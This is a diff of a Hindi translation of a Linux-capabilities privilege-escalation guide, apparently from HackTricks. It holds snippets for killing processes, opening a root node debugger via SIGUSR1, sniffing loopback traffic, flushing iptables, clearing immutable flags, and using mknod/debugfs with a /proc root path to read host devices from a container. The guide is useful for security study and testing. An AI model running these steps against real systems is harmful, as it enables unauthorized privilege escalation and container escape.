-**binary के साथ उदाहरण**
+**बाइनरी के साथ उदाहरण**
 
-मान लें कि **`python`** binary में यह capability है। यदि आप **किसी service या socket configuration** (या service से संबंधित किसी configuration file) को भी modify कर सकते हैं, तो आप उसमें backdoor डाल सकते हैं। फिर उस service से संबंधित process को kill करके, नई configuration file के आपके backdoor के साथ execute होने का इंतज़ार कर सकते हैं।
+मान लें कि **`python`** बाइनरी में यह क्षमता है। यदि आप **किसी सेवा या सॉकेट का कॉन्फ़िगरेशन भी बदल सकते हैं** (या किसी सेवा से संबंधित कोई भी कॉन्फ़िगरेशन फ़ाइल), तो आप उसमें बैकडोर डाल सकते हैं, और फिर उस सेवा से संबंधित प्रक्रिया को समाप्त करके इंतज़ार कर सकते हैं कि नई कॉन्फ़िगरेशन फ़ाइल आपके बैकडोर के साथ निष्पादित हो।
 
 ```python
 #Use this python code to kill arbitrary processes
@@ -1413,9 +1413,9 @@ pgid = os.getpgid(341)
 os.killpg(pgid, signal.SIGKILL)
 ```
 
-**Privesc with kill**
+**kill से विशेषाधिकार-वृद्धि**
 
-अगर आपके पास kill capabilities हैं और **root के रूप में चल रहा node program** (या किसी दूसरे user के रूप में) मौजूद है, तो आप शायद उसे **signal SIGUSR1 भेज** सकते हैं, जिससे वह **node debugger खोल दे**, और फिर आप उससे connect कर सकें।
+यदि आपके पास kill करने की क्षमता है और **root के रूप में node प्रोग्राम चल रहा है** (या किसी अन्य उपयोगकर्ता के रूप में), तो आप शायद उसे **signal SIGUSR1** **भेज** सकते हैं और उससे **node डीबगर खोल** सकते हैं, जिससे आप कनेक्ट कर सकें।
 
 ```bash
 kill -s SIGUSR1 <nodejs-ps>
@@ -1430,11 +1430,11 @@ kill -s SIGUSR1 <nodejs-ps>
 
 ## CAP_NET_BIND_SERVICE
 
-**यह capability 1024 से नीचे के Internet ports से bind करने की अनुमति देती है।** यह सीधे तौर पर privilege escalation के व्यापक अधिकार नहीं देती।<sup>[[14]](#references)</sup>
+**यह क्षमता 1024 से कम वाले इंटरनेट पोर्टों से बाइंड करने की अनुमति देती है।** यह सीधे तौर पर व्यापक विशेषाधिकार-वृद्धि नहीं देती।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी के साथ उदाहरण**
 
-अगर **`python`** के पास यह capability है, तो यह किसी भी port पर listen कर सकेगा और वहाँ से किसी भी दूसरे port से connect भी कर सकेगा (कुछ services के लिए specific privileged ports से connections ज़रूरी होते हैं)
+यदि **`python`** में यह क्षमता है, तो वह किसी भी पोर्ट पर सुन सकता है और वहाँ से किसी भी अन्य पोर्ट से कनेक्ट भी कर सकता है (कुछ सेवाओं के लिए विशिष्ट विशेषाधिकार वाले पोर्टों से कनेक्शन आवश्यक होते हैं)।
 
 {{#tabs}}
 {{#tab name="Listen"}}
@@ -1466,28 +1466,28 @@ s.connect(('10.10.10.10',500))
 
 ## CAP_NET_RAW
 
-[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) प्रक्रियाओं को **RAW और PACKET sockets बनाने** की अनुमति देता है, जिससे वे मनमाने network packets बना और भेज सकती हैं। इससे containerized environments में packet spoofing, traffic injection और network access controls को bypass करने जैसे सुरक्षा जोखिम पैदा हो सकते हैं। दुर्भावनापूर्ण लोग इसका दुरुपयोग करके container routing में बाधा डाल सकते हैं या host network security से समझौता कर सकते हैं, खासकर जब पर्याप्त firewall सुरक्षा न हो। इसके अलावा, **CAP_NET_RAW** RAW ICMP requests के ज़रिए ping करने जैसी गतिविधियों को भी सक्षम करता है।<sup>[[14]](#references)</sup>
+[**CAP_NET_RAW**](https://man7.org/linux/man-pages/man7/capabilities.7.html) प्रक्रियाओं को **RAW और PACKET सॉकेट बनाने** की अनुमति देता है, जिससे वे मनमाने नेटवर्क पैकेट बना और भेज सकती हैं। इससे कंटेनर-आधारित वातावरणों में सुरक्षा जोखिम पैदा हो सकते हैं, जैसे पैकेट स्पूफ़िंग, ट्रैफ़िक इंजेक्शन और नेटवर्क पहुँच नियंत्रणों को दरकिनार करना। दुर्भावनापूर्ण लोग इसका दुरुपयोग करके कंटेनर रूटिंग में हस्तक्षेप कर सकते हैं या होस्ट नेटवर्क की सुरक्षा से समझौता कर सकते हैं, विशेषकर पर्याप्त फ़ायरवॉल सुरक्षा के बिना। इसके अतिरिक्त, **CAP_NET_RAW** RAW ICMP अनुरोधों के ज़रिए ping जैसे संचालन की सुविधा देता है।<sup>[[14]](#references)</sup>
 
-**उपयुक्त socket interface के साथ इससे packet capture संभव हो सकता है।** यह सीधे तौर पर व्यापक privilege escalation की अनुमति नहीं देता।<sup>[[14]](#references)</sup>
+**उपयुक्त सॉकेट इंटरफ़ेस के साथ इससे पैकेट कैप्चर किया जा सकता है।** यह सीधे तौर पर व्यापक विशेषाधिकार-वृद्धि नहीं देता।<sup>[[14]](#references)</sup>
 
-Credentials उजागर होने का रास्ता जांचने के लिए यह भी पुष्टि करें कि मौजूदा account effective capabilities वाले capture tool को चला सकता है, संबंधित traffic उसके network namespace में दिखने वाले interface से होकर गुजरता है, और authentication material plaintext में भेजा जाता है। उदाहरण के लिए, अगर capture tool उस interface तक पहुंच सकता है, तो unencrypted HTTP पर भेजे गए HTTP Basic credentials loopback पर देखे जा सकते हैं। किसी दूसरे account में जाने के लिए यह भी ज़रूरी है कि पकड़ा गया credential उस दूसरी identity के लिए काम करे; केवल file capability या login request दिखना password reuse साबित नहीं करता।
+क्रेडेंशियल उजागर होने की संभावना के लिए यह भी पुष्टि करें कि मौजूदा खाते में प्रभावी क्षमताओं वाले कैप्चर टूल को चलाने की अनुमति है, संबंधित ट्रैफ़िक उसके नेटवर्क नेमस्पेस में दिखाई देने वाले इंटरफ़ेस से होकर गुज़रता है, और प्रमाणीकरण सामग्री सादे पाठ में भेजी जाती है। उदाहरण के लिए, एन्क्रिप्शन रहित HTTP पर HTTP Basic क्रेडेंशियल loopback पर देखे जा सकते हैं, यदि कैप्चर टूल उस इंटरफ़ेस तक पहुँच सकता हो। किसी दूसरे खाते में जाने के लिए यह भी आवश्यक है कि पकड़ा गया क्रेडेंशियल किसी अन्य पहचान के लिए काम करे; केवल फ़ाइल क्षमता या दिखाई देने वाला लॉगिन अनुरोध पासवर्ड के पुनः उपयोग को साबित नहीं करता।
 
-Wireless host पर, effective `CAP_NET_RAW` वाला `reaver` जैसा executable WPS audit tool, और `iw dev` के ज़रिए दिखने वाला AP तथा monitor-mode interface—ये जांच के लिए एक और संकेत हैं। यह **उपयोगी privilege escalation का प्रमाण नहीं** है: AP को ऐसा WPS PIN authentication उपलब्ध कराना होगा जिस पर प्रभावी lockout न हो, wireless interface से पहुंच योग्य होना होगा, और PSK उजागर करना होगा; host पर privilege तभी बदलेगा जब वह PSK किसी account के लिए दोबारा इस्तेमाल किया गया हो। Passive enumeration में interface modes और capabilities की जानकारी दें, probes न भेजें और PIN आज़माएं नहीं। WPS PIN की कमजोरी के लिए [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755) और tool के व्यवहार के लिए [Reaver की project documentation](https://github.com/shift/reaver-wps) देखें।
+वायरलेस होस्ट पर, प्रभावी `CAP_NET_RAW` वाला `reaver` जैसा निष्पादन योग्य WPS ऑडिट टूल, साथ ही AP और `iw dev` के ज़रिए दिखने वाला मॉनिटर-मोड इंटरफ़ेस, समीक्षा का एक अन्य संकेत है। यह उपयोगी विशेषाधिकार-वृद्धि का **प्रमाण नहीं** है: AP को बिना प्रभावी लॉकआउट के WPS PIN प्रमाणीकरण उपलब्ध कराना चाहिए, वायरलेस इंटरफ़ेस से उस तक पहुँचा जा सकना चाहिए और उसे PSK बताना चाहिए; होस्ट के विशेषाधिकार तभी बदलते हैं जब उस PSK का किसी खाते के लिए दोबारा उपयोग किया गया हो। निष्क्रिय गणना में इंटरफ़ेस के मोड और क्षमताओं की रिपोर्ट होनी चाहिए, न कि प्रोब भेजे जाने चाहिए या PIN आज़माए जाने चाहिए। WPS PIN की कमजोरी के लिए [CERT/CC VU#723755](https://www.kb.cert.org/vuls/id/723755) और टूल के व्यवहार के लिए [Reaver का प्रोजेक्ट दस्तावेज़](https://github.com/shift/reaver-wps) देखें।
 
-**Binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-अगर binary **`tcpdump`** में यह capability है, तो आप इसका इस्तेमाल network information capture करने के लिए कर सकते हैं।
+अगर बाइनरी **`tcpdump`** में यह क्षमता है, तो आप इसका उपयोग नेटवर्क जानकारी कैप्चर करने के लिए कर पाएँगे।
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/sbin/tcpdump = cap_net_raw+ep
 ```
 
-यदि **environment** यह capability देता है, तो **`tcpdump`** इसका उपयोग traffic sniff करने के लिए भी कर सकता है।<sup>[[14]](#references)</sup>
+अगर **पर्यावरण** यह क्षमता देता है, तो **`tcpdump`** इसका उपयोग ट्रैफ़िक सूँघने के लिए भी कर सकता है।<sup>[[14]](#references)</sup>
 
-**binary 2 के साथ उदाहरण**
+**बाइनरी का उदाहरण 2**
 
-निम्न उदाहरण **`python2`** code है, जो "**lo**" (**localhost**) interface के traffic को intercept करने में उपयोगी हो सकता है। यह code [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com) के lab "_The Basics: CAP-NET_BIND + NET_RAW_" से लिया गया है।<sup>[[1]](#references)</sup>
+निम्नलिखित उदाहरण **`python2`** कोड है, जो "**lo**" (**लोकलहोस्ट**) इंटरफ़ेस के ट्रैफ़िक को इंटरसेप्ट करने में उपयोगी हो सकता है। यह कोड [https://attackdefense.pentesteracademy.com/](https://attackdefense.pentesteracademy.com) के लैब "_The Basics: CAP-NET_BIND + NET_RAW_" से लिया गया है।<sup>[[1]](#references)</sup>
 
 ```python
 import socket
@@ -1535,13 +1535,13 @@ while True:
 
 ## CAP_NET_ADMIN + CAP_NET_RAW
 
-[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) धारक को मौजूदा network namespace में **network configurations बदलने** की शक्ति देता है, जिसमें firewall settings, routing tables, socket permissions और network interface settings शामिल हैं। यह उस namespace में किसी interface पर promiscuous mode भी सक्षम कर सकता है; इससे उस interface तक पहुँचने वाला traffic उजागर हो सकता है, लेकिन इससे अपने-आप दूसरे network namespaces में मौजूद मनमाने interfaces को sniff करने की अनुमति नहीं मिलती।<sup>[[14]](#references)</sup>
+[**CAP_NET_ADMIN**](https://man7.org/linux/man-pages/man7/capabilities.7.html) धारक को मौजूदा नेटवर्क नेमस्पेस में फ़ायरवॉल सेटिंग, रूटिंग टेबल, सॉकेट अनुमतियों और नेटवर्क इंटरफ़ेस सेटिंग सहित **नेटवर्क कॉन्फ़िगरेशन बदलने** की शक्ति देता है। यह उस नेमस्पेस के किसी इंटरफ़ेस पर प्रॉमिस्क्युअस मोड भी सक्षम कर सकता है; इससे उस इंटरफ़ेस तक पहुँचने वाला ट्रैफ़िक दिखाई दे सकता है, लेकिन इससे अपने आप अन्य नेटवर्क नेमस्पेस के मनमाने इंटरफ़ेस को सूँघने की अनुमति नहीं मिलती।<sup>[[14]](#references)</sup>
 
-ये operations process के **मौजूदा network namespace** को प्रभावित करते हैं। Host के network state पर नियंत्रण के लिए `--network=host`, Kubernetes में `hostNetwork: true`, या namespace में प्रवेश करने के लिए अलग primitive की आवश्यकता होती है। `CAP_NET_RAW` अकेले कोई generic host shell नहीं है, लेकिन यह एक documented, protocol-specific escape में शामिल रहा है: एक ऐतिहासिक GCE chain में root, host network namespace, `CAP_NET_ADMIN`, `CAP_NET_RAW`, plaintext metadata traffic और SSH key inject करने के लिए raceable guest-agent request का संयोजन था। पूरी prerequisites और modern HTTPS metadata caveats के लिए [GCP - Network Docker Escape](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html) देखें।
+ये कार्रवाइयाँ प्रक्रिया के **मौजूदा नेटवर्क नेमस्पेस** को प्रभावित करती हैं। होस्ट नेटवर्क-स्थिति पर नियंत्रण के लिए `--network=host`, Kubernetes का `hostNetwork: true`, या अलग नेमस्पेस-प्रवेश प्रिमिटिव आवश्यक है। केवल `CAP_NET_RAW` से सामान्य होस्ट शेल नहीं मिलता, लेकिन इसका उपयोग एक दस्तावेज़ीकृत, प्रोटोकॉल-विशिष्ट बच निकलने के तरीके में हुआ है: एक ऐतिहासिक GCE शृंखला में रूट, होस्ट नेटवर्क नेमस्पेस, `CAP_NET_ADMIN`, `CAP_NET_RAW`, सादा-पाठ मेटाडेटा ट्रैफ़िक और SSH कुंजी डालने के लिए अतिथि एजेंट के अनुरोध के साथ रेस की जा सकने वाली स्थिति शामिल थी। पूरी पूर्वापेक्षाओं और आधुनिक HTTPS मेटाडेटा संबंधी सावधानियों के लिए [GCP - Network Docker Escape](https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-network-docker-escape.html) देखें।
 
-**binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-मान लें कि **python binary** में ये capabilities हैं।
+मान लीजिए कि **python बाइनरी** में ये क्षमताएँ हैं।
 
 ```python
 #Dump iptables filter table rules
@@ -1557,11 +1557,11 @@ iptc.easy.flush_table('filter')
 
 ## CAP_LINUX_IMMUTABLE
 
-**यह capability immutable और append-only जैसे inode flags को संशोधित करने की अनुमति देती है। यह सीधे तौर पर व्यापक privilege escalation की अनुमति नहीं देती।**<sup>[[14]](#references)</sup>
+**यह क्षमता अपरिवर्तनीय और केवल-जोड़े-जाने योग्य जैसे इनोड फ़्लैग संशोधित करने की अनुमति देती है।** यह सीधे तौर पर विशेषाधिकार-वृद्धि की व्यापक क्षमता नहीं देती।<sup>[[14]](#references)</sup>
 
-**binary के साथ उदाहरण**
+**बाइनरी का उदाहरण**
 
-यदि आपको पता चलता है कि कोई file immutable है और python के पास यह capability है, तो आप **immutable attribute हटा सकते हैं और file को संशोधित करने योग्य बना सकते हैं:**
+अगर आपको कोई फ़ाइल अपरिवर्तनीय मिलती है और python में यह क्षमता है, तो आप **अपरिवर्तनीय विशेषता हटाकर फ़ाइल को संशोधन योग्य बना सकते हैं:**
 
 ```python
 #Check that the file is imutable
@@ -1588,10 +1588,10 @@ with open('/path/to/file.sh', 'a') as f:
     f.write('New content for the file\n')
 ```
 
-`FS_IOC_GETFLAGS` और `FS_IOC_SETFLAGS` operations inode flags को पढ़ते और अपडेट करते हैं; `FS_IMMUTABLE_FL` immutable flag है, जिसे यह उदाहरण clear करता है।<sup>[[27]](#references)</sup>
+`FS_IOC_GETFLAGS` और `FS_IOC_SETFLAGS` ऑपरेशन इनोड फ़्लैग पढ़ते और अपडेट करते हैं; `FS_IMMUTABLE_FL` वह अपरिवर्तनीय फ़्लैग है जिसे इस उदाहरण में हटाया जाता है।<sup>[[27]](#references)</sup>
 
 > [!TIP]
-> ध्यान दें कि आमतौर पर यह immutable attribute इस तरह set और remove किया जाता है:
+> ध्यान दें कि आम तौर पर यह अपरिवर्तनीय विशेषता इस तरह सेट और हटाई जाती है:
 >
 > ```bash
 > sudo chattr +i file.txt
@@ -1600,18 +1600,18 @@ with open('/path/to/file.sh', 'a') as f:
 
 ## CAP_SYS_CHROOT
 
-[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) `chroot(2)` system call चलाने की अनुमति देता है। इससे ज्ञात तकनीकों के ज़रिए कमज़ोर तरीके से बनाए गए `chroot(2)` jail से बाहर निकला जा सकता है।<sup>[[11]](#references)[[14]](#references)</sup>
+[**CAP_SYS_CHROOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) `chroot(2)` सिस्टम कॉल के निष्पादन की अनुमति देता है, जिससे ज्ञात तरीकों से कमज़ोर ढंग से बनाए गए `chroot(2)` जेल से बाहर निकलना संभव हो सकता है।<sup>[[11]](#references)[[14]](#references)</sup>
 
-यह **chroot-jail से बाहर निकलने की क्षमता है, अपने-आप में container से host में escape करने की क्षमता नहीं**। यह न तो host filesystem को उजागर करता है और न ही उसकी permissions को bypass करता है। यदि host root पहले से mounted है या `/proc/<pid>/root` के ज़रिए पहुँच योग्य है, तो `chroot()` केवल उस मौजूदा tree को process का pathname root बनाता है। अलग से, `setns(2)` के ज़रिए mount namespaces बदलने के लिए caller के user namespace में `CAP_SYS_CHROOT` और `CAP_SYS_ADMIN` दोनों, और target mount namespace के मालिक user namespace में `CAP_SYS_ADMIN` आवश्यक हैं।<sup>[[14]](#references)</sup>
+यह **chroot-जेल से बाहर निकलने की क्षमता है, अपने-आप में कंटेनर से होस्ट तक पहुँचने का तरीका नहीं**। यह न तो होस्ट फ़ाइल सिस्टम को उजागर करता है, न ही उसकी अनुमतियों को दरकिनार करता है। यदि होस्ट रूट पहले से माउंट किया गया है या `/proc/<pid>/root` के माध्यम से पहुँच योग्य है, तो `chroot()` केवल उस मौजूदा ट्री को प्रक्रिया का पाथनेम रूट बनाता है। अलग से, `setns(2)` के साथ माउंट नेमस्पेस बदलने के लिए कॉलर के यूज़र नेमस्पेस में `CAP_SYS_CHROOT` और `CAP_SYS_ADMIN` दोनों की आवश्यकता होती है, साथ ही उस यूज़र नेमस्पेस में `CAP_SYS_ADMIN` की भी, जिसके स्वामित्व में लक्ष्य माउंट नेमस्पेस है।<sup>[[14]](#references)</sup>
 
-- [How to break out from various chroot solutions](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf).<sup>[[11]](#references)</sup>
-- [chw00t: chroot escape tool](https://github.com/earthquake/chw00t/)
+- [विभिन्न chroot समाधानों से बाहर निकलने का तरीका](https://deepsec.net/docs/Slides/2015/Chw00t_How_To_Break%20Out_from_Various_Chroot_Solutions_-_Bucsay_Balazs.pdf)।<sup>[[11]](#references)</sup>
+- [chw00t: chroot से बाहर निकलने का टूल](https://github.com/earthquake/chw00t/)
 
 ## CAP_SYS_BOOT
 
-[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) system restart के लिए `reboot(2)` system call चलाने की अनुमति देता है, जिसमें `LINUX_REBOOT_CMD_RESTART2` जैसे commands शामिल हैं। यह नए या signed crash kernels लोड करने के लिए `kexec_load(2)` और Linux 3.17 से `kexec_file_load(2)` को भी सक्षम करता है।<sup>[[14]](#references)</sup>
+[**CAP_SYS_BOOT**](https://man7.org/linux/man-pages/man7/capabilities.7.html) सिस्टम रीस्टार्ट करने के लिए `reboot(2)` सिस्टम कॉल के निष्पादन की अनुमति देता है, जिसमें `LINUX_REBOOT_CMD_RESTART2` जैसे कमांड शामिल हैं; यह नए या हस्ताक्षरित क्रैश कर्नेल लोड करने के लिए `kexec_load(2)` और Linux 3.17 से `kexec_file_load(2)` को भी सक्षम करता है।<sup>[[14]](#references)</sup>
 
-एक private PID namespace के भीतर, समर्थित `reboot()` request host को reboot करने के बजाय उस namespace की init process को terminate करती है। इसलिए host को reboot करने के लिए initial PID namespace आवश्यक है, जो सामान्यतः host PID sharing के ज़रिए उपलब्ध होता है। kexec-आधारित takeover के लिए इसके अतिरिक्त compatible image, उपलब्ध syscall, और permissive lockdown तथा signature policy आवश्यक हैं। केवल इस capability को validate करने के लिए shared host पर इनमें से कोई operation न चलाएँ:
+निजी PID नेमस्पेस के भीतर, समर्थित `reboot()` अनुरोध होस्ट को रीबूट करने के बजाय उस नेमस्पेस की init प्रक्रिया को समाप्त करता है। इसलिए होस्ट को रीबूट करने का प्रभाव पाने के लिए शुरुआती PID नेमस्पेस की आवश्यकता होती है, जो आम तौर पर होस्ट PID साझा करने के माध्यम से संभव होता है। kexec के ज़रिए नियंत्रण हासिल करने के लिए इसके अतिरिक्त एक संगत इमेज, उपलब्ध syscall और अनुमति देने वाली लॉकडाउन व हस्ताक्षर नीति की आवश्यकता होती है। केवल क्षमता की पुष्टि करने के लिए साझा होस्ट पर इनमें से कोई भी कार्रवाई न करें:
 
 ```bash
 capsh --print | grep cap_sys_boot
@@ -1622,30 +1622,30 @@ cat /sys/kernel/security/lockdown 2>/dev/null
 
 ## CAP_SYSLOG
 
-[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) को Linux 2.6.37 में व्यापक **CAP_SYS_ADMIN** से अलग किया गया था, ताकि विशेष रूप से `syslog(2)` call का उपयोग करने की क्षमता दी जा सके। यह capability, `kptr_restrict` setting 1 पर होने पर, `/proc` और ऐसे ही interfaces के ज़रिए kernel addresses देखने की सुविधा देती है। यह setting kernel addresses के exposure को नियंत्रित करती है। Linux 2.6.39 से `kptr_restrict` का default 0 है, जिसका अर्थ है कि kernel addresses expose होते हैं। हालांकि, सुरक्षा कारणों से कई distributions इसे 1 (uid 0 को छोड़कर addresses छिपाएँ) या 2 (हमेशा addresses छिपाएँ) पर सेट करती हैं।<sup>[[14]](#references)</sup>
+[**CAP_SYSLOG**](https://man7.org/linux/man-pages/man7/capabilities.7.html) को Linux 2.6.37 में व्यापक **CAP_SYS_ADMIN** से अलग किया गया था, ताकि विशेष रूप से `syslog(2)` कॉल के उपयोग की क्षमता दी जा सके। जब `kptr_restrict` सेटिंग 1 पर हो, तब यह क्षमता `/proc` और इसी तरह के इंटरफ़ेस के ज़रिए कर्नेल पतों को देखने की अनुमति देती है; यह सेटिंग कर्नेल पतों के खुलासे को नियंत्रित करती है। Linux 2.6.39 से `kptr_restrict` का डिफ़ॉल्ट मान 0 है, यानी कर्नेल पते उजागर होते हैं; हालांकि, सुरक्षा कारणों से कई वितरण इसे 1 (uid 0 को छोड़कर पतों को छिपाना) या 2 (पतों को हमेशा छिपाना) पर सेट करते हैं।<sup>[[14]](#references)</sup>
 
-इसके अलावा, `dmesg_restrict` के 1 पर सेट होने पर **CAP_SYSLOG** `dmesg` output तक पहुँचने की अनुमति देता है। इन बदलावों के बावजूद, ऐतिहासिक कारणों से **CAP_SYS_ADMIN** में `syslog` operations करने की क्षमता बनी रहती है।<sup>[[14]](#references)</sup>
+इसके अलावा, **CAP_SYSLOG** `dmesg` आउटपुट तक पहुँच की अनुमति देता है, जब `dmesg_restrict` का मान 1 हो। इन बदलावों के बावजूद, ऐतिहासिक कारणों से **CAP_SYS_ADMIN** के पास `syslog` ऑपरेशन करने की क्षमता बनी रहती है।<sup>[[14]](#references)</sup>
 
 ## CAP_MKNOD
 
-[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html), `mknod` system call की functionality को regular files, FIFOs (named pipes) या UNIX domain sockets बनाने से आगे बढ़ाता है। यह विशेष रूप से special files बनाने की अनुमति देता है, जिनमें शामिल हैं:<sup>[[14]](#references)</sup>
+[**CAP_MKNOD**](https://man7.org/linux/man-pages/man7/capabilities.7.html) `mknod` सिस्टम कॉल की कार्यक्षमता को सामान्य फ़ाइलें, FIFO (नामित पाइप) या UNIX डोमेन सॉकेट बनाने से आगे बढ़ाता है। यह विशेष रूप से विशेष फ़ाइलें बनाने की अनुमति देता है, जिनमें शामिल हैं:<sup>[[14]](#references)</sup>
 
-- **S_IFCHR**: Character special files, जैसे terminals वाले devices।
-- **S_IFBLK**: Block special files, जैसे disks वाले devices।
+- **S_IFCHR**: कैरेक्टर विशेष फ़ाइलें, जैसे टर्मिनल।
+- **S_IFBLK**: ब्लॉक विशेष फ़ाइलें, जैसे डिस्क।
 
-यह capability उन processes के लिए उपयोगी है जिन्हें device files बनाने की ज़रूरत होती है, जिनमें character या block devices शामिल हैं।<sup>[[14]](#references)</sup>
+यह क्षमता उन प्रक्रियाओं के लिए उपयोगी है जिन्हें डिवाइस फ़ाइलें, जिनमें कैरेक्टर या ब्लॉक डिवाइस शामिल हैं, बनाने की आवश्यकता होती है।<sup>[[14]](#references)</sup>
 
-यह Docker के documented default capability set में शामिल है; यह मानने के बजाय कि हर deployment में एक जैसे defaults हैं, वास्तविक runtime configuration जाँचें ([Moby default capability list](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19))।<sup>[[19]](#references)</sup>
+यह Docker की दस्तावेज़ित डिफ़ॉल्ट क्षमता-समूह में शामिल है; यह मानने के बजाय कि हर डिप्लॉयमेंट में एक जैसे डिफ़ॉल्ट इस्तेमाल होते हैं, वास्तविक रनटाइम कॉन्फ़िगरेशन की पुष्टि करें ([Moby की डिफ़ॉल्ट क्षमता सूची](https://github.com/moby/moby/blob/master/oci/caps/defaults.go#L6-L19))।<sup>[[19]](#references)</sup>
 
-Container escape के लिए, `CAP_MKNOD` किसी वास्तविक host device का अनुपस्थित handle बना सकता है, लेकिन यह **न तो** underlying device बनाता है **और न ही** device cgroup को bypass करता है। पूरी प्रक्रिया के लिए ज़रूरी है:
+कंटेनर से बाहर निकलने के लिए, `CAP_MKNOD` किसी वास्तविक होस्ट डिवाइस तक पहुँचने के लिए अनुपस्थित हैंडल बना सकता है, लेकिन यह **नहीं** अंतर्निहित डिवाइस बनाता है और **नहीं** डिवाइस cgroup को दरकिनार करता है। पूरी प्रक्रिया के लिए आवश्यक है:
 
-1. Initial user namespace में Effective `CAP_MKNOD`, क्योंकि device creation namespaced नहीं है।
-2. वास्तविक host device के लिए सही block या character type और major/minor numbers।
-3. उस device को open करने की device-cgroup permission।
-4. Filesystem को समझने वाला compatible reader, या block filesystem mount करने के लिए `CAP_SYS_ADMIN`।
-5. Node बनाने और इस्तेमाल करने की filesystem और LSM permission।
+1. शुरुआती यूज़र नेमस्पेस में प्रभावी `CAP_MKNOD`, क्योंकि डिवाइस बनाना नेमस्पेस के दायरे में नहीं आता।
+2. किसी वास्तविक होस्ट डिवाइस के लिए सही ब्लॉक या कैरेक्टर प्रकार और मेजर/माइनर नंबर।
+3. उस डिवाइस को खोलने की डिवाइस-cgroup अनुमति।
+4. फ़ाइल सिस्टम के अनुकूल रीडर, या ब्लॉक फ़ाइल सिस्टम को माउंट करने के लिए `CAP_SYS_ADMIN`।
+5. नोड बनाने और उसका उपयोग करने के लिए फ़ाइल सिस्टम और LSM की अनुमति।
 
-ऐसे ext-family lab block device के लिए जिसके वास्तविक major/minor numbers `252:1` हैं, read-only validation यह है:
+ऐसे ext-परिवार के लैब ब्लॉक डिवाइस के लिए, जिसके वास्तविक मेजर/माइनर नंबर `252:1` हैं, केवल-पठन सत्यापन इस प्रकार है:
 
 ```bash
 mknod /dev/ht-node-root b 252 1
@@ -1654,11 +1654,11 @@ debugfs -R 'cat /etc/hostname' /dev/ht-node-root
 rm /dev/ht-node-root
 ```
 
-`/sys/class/block/<device>/dev` द्वारा रिपोर्ट किए गए नंबरों से नंबर बदलें। यदि node बन जाता है, लेकिन उसे खोलने पर `Operation not permitted` मिलता है, तो device cgroup अब भी access को रोक रहा है। यह उस container में सामान्य परिणाम है जिसमें Docker का default `CAP_MKNOD` तो है, लेकिन किसी device की explicit अनुमति नहीं है।
+नंबरों को `/sys/class/block/<device>/dev` द्वारा बताए गए नंबरों से बदलें। यदि नोड बन जाता है, लेकिन उसे खोलने पर `Operation not permitted` मिलता है, तो डिवाइस cgroup अब भी पहुँच रोक रहा है। यह उस कंटेनर में सामान्य परिणाम है जिसे स्पष्ट डिवाइस अनुमति के बिना केवल Docker का डिफ़ॉल्ट `CAP_MKNOD` मिला हो।
 
-एक अलग **two-foothold local privilege-escalation** technique भी है, जिसे direct container device access से भ्रमित नहीं करना चाहिए। उस container में चल रही root process, जो initial user namespace साझा करती है, block-device node बना सकती है। वहीं, host पर matching UID वाला unprivileged shell उस node को `/proc/<container-pid>/root` के ज़रिए खोलता है। इसके बाद open का मूल्यांकन host shell के cgroup में होता है, इसलिए container का device-cgroup denial अब device को सुरक्षित नहीं रखता।<sup>[[7]](#references)</sup>
+एक अलग **दो-आश्रय वाला स्थानीय विशेषाधिकार-वृद्धि** तरीका भी है, जिसे कंटेनर डिवाइस तक सीधी पहुँच से भ्रमित नहीं करना चाहिए। ऐसा कंटेनर, जो शुरुआती user namespace साझा करता है, उसमें चल रही root प्रक्रिया ब्लॉक-डिवाइस नोड बना सकती है; वहीं होस्ट पर समान UID वाला गैर-विशेषाधिकार प्राप्त शेल `/proc/<container-pid>/root` के ज़रिए उस नोड को खोलता है। इसके बाद open का मूल्यांकन होस्ट शेल के cgroup में होता है, इसलिए कंटेनर का device-cgroup निषेध अब डिवाइस की सुरक्षा नहीं करता।<sup>[[7]](#references)</sup>
 
-Container के अंदर node बनाएँ और मौजूदा host foothold के UID के रूप में चल रही एक process को चालू रखें:
+कंटेनर के भीतर नोड बनाएँ और पहले से मौजूद होस्ट foothold के UID से एक प्रक्रिया चलती रहने दें:
 
 ```bash
 host_uid=1000 # Replace with the UID of the existing unprivileged host shell.
@@ -1673,7 +1673,7 @@ fi
 su -s /bin/sh "$bridge_user" -c 'sleep 600'
 ```
 
-मौजूदा host shell से, उस UID के साथ, sleeping container process का host PID पहचानें और डिवाइस के path के रूप में उसके procfs root का उपयोग करें:
+उस UID वाले मौजूदा होस्ट शेल से, सोती हुई कंटेनर प्रक्रिया का होस्ट PID पहचानें और डिवाइस के पथ के रूप में उसके procfs root का उपयोग करें:
 
 ```bash
 container_pid=<host-pid-of-the-matching-uid-process>
@@ -1681,40 +1681,40 @@ stat "/proc/${container_pid}/root/dev/ht-node-root"
 debugfs -R 'cat /etc/hostname' "/proc/${container_pid}/root/dev/ht-node-root"
 ```
 
